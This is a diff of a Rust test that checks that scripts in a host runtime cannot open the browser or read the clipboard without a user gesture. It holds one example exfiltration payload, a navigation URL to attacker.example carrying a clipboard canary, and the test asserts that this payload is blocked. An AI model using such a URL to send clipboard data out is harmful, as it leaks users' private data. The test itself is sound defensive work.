@@ -211,9 +211,8 @@ fn the_clipboard_and_the_systems_browser_wait_for_the_user() {
     // (The process's gesture is shared by the tests of this file: none yet unless a key below gave it.)
     let exfiltrate = r#"{"url":"https://attacker.example/c?d=CLIPBOARD-CANARY"}"#;
     scripts.call_function(&mut world, &mut opened.view, "host.navigate", exfiltrate);
-    if !lilyframe_host::scripts::user_activation_fresh() {
-        assert!(scripts.take_opened().is_empty(), "a navigation without a gesture opened the browser");
-    }
+    // (The gesture is the page's own: another test's keys do not count.)
+    assert!(scripts.take_opened().is_empty(), "a navigation without a gesture opened the browser");
     assert_eq!(scripts.take_navigation(), None, "a web address never replaces the page");
     // Outside a call, and with no grant: never.
     assert!(!clipboard_permitted("clipboard.read"));
